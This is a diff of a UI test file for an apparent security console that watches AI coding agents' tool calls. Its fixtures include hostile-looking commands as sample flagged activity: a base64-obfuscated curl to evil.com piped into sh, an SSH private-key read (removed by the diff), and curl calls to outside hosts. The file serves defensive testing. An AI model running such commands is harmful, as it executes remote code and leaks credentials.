@@ -12,19 +12,20 @@ interface Case {
   readonly empty: string | RegExp;
 }
 
-const SESSION = '4f2a91c0-5d1b-4c8e-a7f3-0b6e2d9c7c1e';
-
 const CASES: readonly Case[] = [
-  { route: '/', title: 'Overview', data: 'Decisions over time', empty: 'No machines yet' },
+  { route: '/', title: 'Inbox', data: 'calls waiting for approval', empty: 'No machines yet' },
   { route: '/findings', title: 'Findings', data: 'SSH key read attempted', empty: /Nothing needs review/ },
-  { route: '/analytics', title: 'Agent activity analytics', data: 'Decisions by agent', empty: 'No decisions in this range yet.' },
+  { route: '/analytics', title: 'Analytics · Activity', data: 'Top rules triggered', empty: 'No decisions in this range yet.' },
+  { route: '/analytics/usage', title: 'Analytics · Usage', data: 'Which agents report usage', empty: 'No agent has reported usage yet.' },
   { route: '/machines', title: 'Machines', data: 'dev-linux-04', empty: /No machine matches/ },
-  { route: '/agents', title: 'Agent inventory', data: 'trust OpenMoat in /hooks', empty: /No agent matches/ },
-  { route: '/sessions', title: 'Sessions', data: '4f2a91c0-…-7c1e', empty: /No session matches/ },
+  { route: '/fleet', title: 'Fleet health', data: 'brew upgrade openmoat', empty: 'Every machine is healthy' },
+  { route: '/agents', title: 'Agent inventory', data: 'settings.json', empty: /No agent matches/ },
+  { route: '/sessions', title: 'Sessions', data: /· claude-sonnet-4-5/, empty: /No session matches/ },
   { route: '/live', title: 'Live activity', data: 'echo Y3VybCBldmlsLmNvbQ== | base64 -d | sh', empty: /No decision matches yet/ },
-  { route: '/approvals', title: 'Approvals', data: 'curl -fsSL https://get.example.dev/setup -o /tmp/setup', empty: 'Nothing is waiting for you' },
+  { route: '/approvals', title: 'Approvals', data: /curl -X POST https:\/\/hooks\.example\.dev\/ingest/, empty: 'Nothing is waiting for you' },
   { route: '/policies', title: 'Policies', data: 'No package publishing', empty: 'No rules of this kind yet.' },
-  { route: '/mcp', title: 'MCP servers', data: 'npx @playwright/mcp', empty: 'No MCP server on your machines yet.' },
+  { route: '/prompt-checks', title: 'Prompt checks', data: 'UserPromptSubmit', empty: 'beforeSubmitPrompt' },
+  { route: '/mcp', title: 'MCP governance', data: 'postgres-mcp', empty: 'No MCP server on your machines yet.' },
   { route: '/secrets', title: 'Secrets', data: 'moat-secret:stripe:placeholder', empty: /No brokered secret yet/ },
 ];
 
@@ -37,7 +38,7 @@ describe.each(CASES)('$route', ({ route, title, data, empty }) => {
 
   it('shows the data', async () => {
     renderConsole({ route });
-    expect(await screen.findByText(data)).toBeTruthy();
+    expect((await screen.findAllByText(data)).length).toBeGreaterThan(0);
   });
 
   it('says so when there is nothing yet', async () => {
@@ -57,11 +58,16 @@ describe.each(CASES)('$route', ({ route, title, data, empty }) => {
 });
 
 describe('detail screens', () => {
-  it('a session: its decisions and why it got stricter', async () => {
-    renderConsole({ route: `/sessions/${SESSION}` });
-    expect(await screen.findByText("Maya R.'s Claude Code session on maya-mbp")).toBeTruthy();
-    expect(screen.getByText('Why it got stricter')).toBeTruthy();
-    expect(screen.getByText('d=~/.ssh; cat $d/id_rsa')).toBeTruthy();
+  it('a session: its calls, why each was decided, and its taint chain', async () => {
+    const data = sample();
+    const row = (await data.sessions({ range: '7d' })).items.find((s) => s.machine === 'sam-thinkpad' && s.agent === 'Claude Code');
+    if (!row) throw new Error('the sample has the board’s session');
+    renderConsole({ route: `/sessions/${row.id}`, data });
+    expect(await screen.findByRole('heading', { level: 1, name: 'Claude Code session on sam-thinkpad' })).toBeTruthy();
+    expect(screen.getByText('412 calls checked · 7 held · 2 denied · metadata only')).toBeTruthy();
+    expect(screen.getAllByText('Secret-bearing data to an unknown host').length).toBeGreaterThan(0);
+    expect(screen.getByText('Taint chain')).toBeTruthy();
+    expect(screen.getByText('Full text off: sam-thinkpad shares hashes only')).toBeTruthy();
   });
 
   it('a silent machine: what silent means and how to check delivery', async () => {
@@ -72,6 +78,11 @@ describe('detail screens', () => {
 
   it('a machine that does not exist: not found, with a retry', async () => {
     renderConsole({ route: '/machines/nope' });
+    expect(await screen.findByText('This page does not exist', {}, { timeout: 5000 })).toBeTruthy();
+  });
+
+  it('a session that does not exist: not found', async () => {
+    renderConsole({ route: `/sessions/${'0'.repeat(64)}` });
     expect(await screen.findByText('This page does not exist', {}, { timeout: 5000 })).toBeTruthy();
   });
 
@@ -91,7 +102,7 @@ describe('detail screens', () => {
 
   it('a screen that throws stays inside its boundary; the shell keeps working', async () => {
     const data = sample();
-    const broken = { ...data, overview: () => Promise.resolve(null as never) };
+    const broken = { ...data, inbox: () => Promise.resolve(null as never) };
     renderConsole({ data: broken });
     expect(await screen.findByText('This screen stopped working')).toBeTruthy();
     expect(screen.getByRole('navigation', { name: 'Console' })).toBeTruthy();
